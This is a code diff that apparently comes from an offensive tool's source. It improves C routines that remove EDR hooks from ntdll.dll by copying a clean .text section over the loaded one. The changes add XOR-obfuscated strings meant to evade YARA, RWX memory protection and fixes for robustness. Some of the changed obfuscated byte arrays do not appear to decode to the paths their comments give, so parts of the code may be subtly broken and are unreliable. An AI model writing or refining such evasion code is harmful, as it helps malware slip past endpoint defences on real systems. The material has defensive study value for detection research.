@@ -13,7 +13,7 @@
  * 6. Restore original memory protection
  *
  * R&D v2 improvements:
- * - PAGE_READWRITE instead of PAGE_EXECUTE_READWRITE during copy
+ * - PAGE_EXECUTE_READWRITE (brief RWX window) instead of PAGE_READWRITE during copy
  * - XOR-obfuscated path/module strings (anti-YARA)
  * - Rewritten as pure C (eliminates x86_64-w64-mingw32-g++ dependency)
  */
@@ -35,19 +35,19 @@ static char* uh_decrypt_str(const BYTE* enc, int len, char* buf) {
 }
 
 /* "ntdll.dll" */
-static const BYTE ENC_UH_NTDLL[] = {0x34,0x2E,0x3E,0x36,0x36,0x76,0x3E,0x36,0x36};
+static const BYTE ENC_UH_NTDLL[] = {0x34,0x2E,0x3E,0x36,0x36,0x74,0x3E,0x36,0x36};
 
 /* "C:\Windows\System32\ntdll.dll"
    XOR each byte with 0x5A: */
 static const BYTE ENC_NTDLL_PATH1[] = {
-    0x19,0x7A,0x72,0x0D,0x37,0x34,0x3E,0x3D,0x2D,0x29,0x72,0x09,0x2F,0x29,0x2E,0x3F,
-    0x37,0x69,0x68,0x72,0x34,0x2E,0x3E,0x36,0x36,0x76,0x3E,0x36,0x36
+    0x19,0x60,0x06,0x0D,0x33,0x34,0x3E,0x35,0x2D,0x29,0x06,0x09,0x23,0x29,0x2E,0x3F,
+    0x37,0x69,0x68,0x06,0x34,0x2E,0x3E,0x36,0x36,0x74,0x3E,0x36,0x36
 };
 
 /* "C:\Windows\SysWOW64\ntdll.dll" */
 static const BYTE ENC_NTDLL_PATH2[] = {
-    0x19,0x7A,0x72,0x0D,0x37,0x34,0x3E,0x3D,0x2D,0x29,0x72,0x09,0x2F,0x29,0x0D,0x15,
-    0x0D,0x6E,0x6C,0x72,0x34,0x2E,0x3E,0x36,0x36,0x76,0x3E,0x36,0x36
+    0x19,0x60,0x06,0x0D,0x33,0x34,0x3E,0x35,0x2D,0x29,0x06,0x09,0x23,0x29,0x0D,0x15,
+    0x0D,0x6C,0x6E,0x06,0x34,0x2E,0x3E,0x36,0x36,0x74,0x3E,0x36,0x36
 };
 
 /* Global status */
@@ -91,8 +91,11 @@ static LPVOID ReadFileToBuffer(const char* filePath, DWORD* outSize) {
 
 /**
  * Find .text section in a PE image.
+ * Returns NULL on failure. NULL-safe: if peBase is NULL, returns NULL.
  */
 static PIMAGE_SECTION_HEADER FindTextSection(LPVOID peBase) {
+    if (!peBase) return NULL;  /* defense-in-depth: never dereference NULL */
+
     PIMAGE_DOS_HEADER dosHeader = (PIMAGE_DOS_HEADER)peBase;
     if (dosHeader->e_magic != IMAGE_DOS_SIGNATURE) return NULL;
 
@@ -153,7 +156,17 @@ int unhook_ntdll(void) {
         return -1;
     }
 
-    /* Step 3: Find .text sections */
+    /* Step 3: Find .text section in the CLEAN disk buffer only.
+     *
+     * We deliberately do NOT call FindTextSection(hNtdll) on the in-memory
+     * hooked ntdll. Reason: if an EDR has "stomped" (zeroed/overwritten) the
+     * in-memory PE header, e_lfanew points to garbage → we'd calculate a
+     * wrong destination address and memcpy over our own process memory.
+     *
+     * The .text section's VirtualAddress (RVA) is the same in both the disk
+     * PE and the loaded image — the Windows loader maps sections at their
+     * declared RVAs. So we can safely use cleanTextSection->VirtualAddress
+     * with the in-memory hNtdll base to find the hooked .text destination. */
     PIMAGE_SECTION_HEADER cleanTextSection = FindTextSection(cleanNtdll);
     if (!cleanTextSection) {
         VirtualFree(cleanNtdll, 0, MEM_RELEASE);
@@ -161,21 +174,53 @@ int unhook_ntdll(void) {
         return -3;
     }
 
-    PIMAGE_SECTION_HEADER hookedTextSection = FindTextSection(hNtdll);
-    if (!hookedTextSection) {
+    /* Step 4: Calculate addresses and SAFE copy size.
+     *
+     * WHY min(SizeOfRawData, VirtualSize):
+     *   cleanNtdll is a raw file buffer — it holds exactly SizeOfRawData bytes
+     *   for this section (at offset PointerToRawData from the file start).
+     *   VirtualSize is the in-memory footprint which the OS loader zero-pads
+     *   if VirtualSize > SizeOfRawData. Using VirtualSize as the memcpy length
+     *   when copying FROM a raw file buffer reads past the end of the allocation
+     *   → immediate access violation (0xC0000005).
+     *
+     *   We also clamp against fileSize as defense-in-depth in case PointerToRawData
+     *   + SizeOfRawData overflows (malformed PE).
+     */
+    LPVOID cleanTextAddr  = (LPVOID)((BYTE*)cleanNtdll + cleanTextSection->PointerToRawData);
+    /* Destination: module base + clean RVA (robust against header stomping) */
+    LPVOID hookedTextAddr = (LPVOID)((BYTE*)hNtdll    + cleanTextSection->VirtualAddress);
+
+    /* Amount of real data in the raw file for this section */
+    DWORD rawSize = cleanTextSection->SizeOfRawData;
+    DWORD virtSize = cleanTextSection->Misc.VirtualSize;
+
+    /* Safe copy length: capped at what actually exists on disk */
+    DWORD textSize = (rawSize < virtSize) ? rawSize : virtSize;
+
+    /* Bounds check: offset + size must not exceed what we read from disk */
+    DWORD rawOffset = cleanTextSection->PointerToRawData;
+    if (rawOffset > fileSize || (fileSize - rawOffset) < textSize) {
         VirtualFree(cleanNtdll, 0, MEM_RELEASE);
         g_unhook_status = -1;
-        return -3;
+        return -5; /* malformed PE or truncated read */
     }
 
-    /* Step 4: Calculate addresses */
-    LPVOID cleanTextAddr = (LPVOID)((BYTE*)cleanNtdll + cleanTextSection->PointerToRawData);
-    DWORD textSize = cleanTextSection->Misc.VirtualSize;
-    LPVOID hookedTextAddr = (LPVOID)((BYTE*)hNtdll + hookedTextSection->VirtualAddress);
-
-    /* Step 5: RW (NOT RWX) → copy → restore original protection */
+    /* Step 5: RWX → copy → restore original protection.
+     *
+     * WHY PAGE_EXECUTE_READWRITE (not PAGE_READWRITE):
+     *   The restore VirtualProtect call (after memcpy) goes through:
+     *     kernel32!VirtualProtect → kernelbase → ntdll!NtProtectVirtualMemory
+     *   NtProtectVirtualMemory IS INSIDE ntdll's .text section.
+     *   If .text is PAGE_READWRITE (non-executable), the CPU raises a DEP
+     *   violation (STATUS_ACCESS_VIOLATION 0xC0000005) when it tries to
+     *   execute the NtProtectVirtualMemory stub → instant process death.
+     *
+     *   PAGE_EXECUTE_READWRITE keeps .text executable during the copy,
+     *   so the restore call can successfully run NtProtectVirtualMemory.
+     *   The RWX window is ~1μs (just the memcpy duration). */
     DWORD oldProtect, tmp;
-    if (!VirtualProtect(hookedTextAddr, textSize, PAGE_READWRITE, &oldProtect)) {
+    if (!VirtualProtect(hookedTextAddr, textSize, PAGE_EXECUTE_READWRITE, &oldProtect)) {
         VirtualFree(cleanNtdll, 0, MEM_RELEASE);
         g_unhook_status = -1;
         return -4;
@@ -219,6 +264,10 @@ int unhook_ntdll_from_knowndlls(void) {
 
     typedef NTSTATUS (NTAPI *pNtUnmapViewOfSection)(HANDLE, PVOID);
 
+    /* GetProcAddress returns FARPROC; cast to typed fn ptr is the standard
+     * Windows idiom. Suppress -Wcast-function-type for these 4 casts. */
+#pragma GCC diagnostic push
+#pragma GCC diagnostic ignored "-Wcast-function-type"
     pNtOpenSection NtOpenSection =
         (pNtOpenSection)GetProcAddress(hNtdll, "NtOpenSection");
     pNtMapViewOfSection NtMapViewOfSection =
@@ -227,6 +276,7 @@ int unhook_ntdll_from_knowndlls(void) {
         (pRtlInitUnicodeString)GetProcAddress(hNtdll, "RtlInitUnicodeString");
     pNtUnmapViewOfSection NtUnmapViewOfSection =
         (pNtUnmapViewOfSection)GetProcAddress(hNtdll, "NtUnmapViewOfSection");
+#pragma GCC diagnostic pop
 
     if (!NtOpenSection || !NtMapViewOfSection || !RtlInitUnicodeString) return -5;
 
@@ -236,8 +286,11 @@ int unhook_ntdll_from_knowndlls(void) {
     InitializeObjectAttributes(&objAttr, &sectionName, OBJ_CASE_INSENSITIVE, NULL, NULL);
 
     HANDLE hSection = NULL;
+    /* SECTION_MAP_READ only — we just copy bytes, no execute needed.
+     * Requesting SECTION_MAP_EXECUTE causes STATUS_ACCESS_DENIED on
+     * modern Windows for standard (non-admin) processes. */
     NTSTATUS status = NtOpenSection(&hSection,
-        SECTION_MAP_READ | SECTION_MAP_EXECUTE, &objAttr);
+        SECTION_MAP_READ, &objAttr);
     if (status != 0) return -6;
 
     PVOID cleanNtdll = NULL;
@@ -247,20 +300,25 @@ int unhook_ntdll_from_knowndlls(void) {
     CloseHandle(hSection);
     if (status != 0 || !cleanNtdll) return -7;
 
+    /* Only read the clean section header — same header stomping resilience
+     * as unhook_ntdll(). Never call FindTextSection(hNtdll) because the
+     * in-memory PE header may be stomped by EDR. The VirtualAddress RVA
+     * is identical in the clean and loaded images. */
     PIMAGE_SECTION_HEADER cleanText = FindTextSection(cleanNtdll);
-    PIMAGE_SECTION_HEADER hookedText = FindTextSection(hNtdll);
 
-    if (!cleanText || !hookedText) {
+    if (!cleanText) {
         if (NtUnmapViewOfSection) NtUnmapViewOfSection(GetCurrentProcess(), cleanNtdll);
         return -3;
     }
 
     LPVOID cleanAddr = (LPVOID)((BYTE*)cleanNtdll + cleanText->VirtualAddress);
-    LPVOID hookedAddr = (LPVOID)((BYTE*)hNtdll + hookedText->VirtualAddress);
+    LPVOID hookedAddr = (LPVOID)((BYTE*)hNtdll + cleanText->VirtualAddress);
     DWORD textSize = cleanText->Misc.VirtualSize;
 
+    /* Same PAGE_EXECUTE_READWRITE rationale as unhook_ntdll():
+     * PAGE_READWRITE makes NtProtectVirtualMemory non-executable → DEP crash. */
     DWORD oldProtect, tmp;
-    if (VirtualProtect(hookedAddr, textSize, PAGE_READWRITE, &oldProtect)) {
+    if (VirtualProtect(hookedAddr, textSize, PAGE_EXECUTE_READWRITE, &oldProtect)) {
         memcpy(hookedAddr, cleanAddr, textSize);
         VirtualProtect(hookedAddr, textSize, oldProtect, &tmp);
         g_unhook_status = 1;
@@ -306,8 +364,9 @@ int unhook_single_function(const char* function_name) {
             DWORD fileOffset = section->PointerToRawData + (funcOffset - section->VirtualAddress);
             BYTE* cleanFuncAddr = (BYTE*)cleanNtdll + fileOffset;
 
+            /* PAGE_EXECUTE_READWRITE: same DEP constraint as full unhook */
             DWORD oldProtect, tmp;
-            if (VirtualProtect(funcAddr, STUB_SIZE, PAGE_READWRITE, &oldProtect)) {
+            if (VirtualProtect(funcAddr, STUB_SIZE, PAGE_EXECUTE_READWRITE, &oldProtect)) {
                 memcpy(funcAddr, cleanFuncAddr, STUB_SIZE);
                 VirtualProtect(funcAddr, STUB_SIZE, oldProtect, &tmp);
                 g_functions_unhooked++;
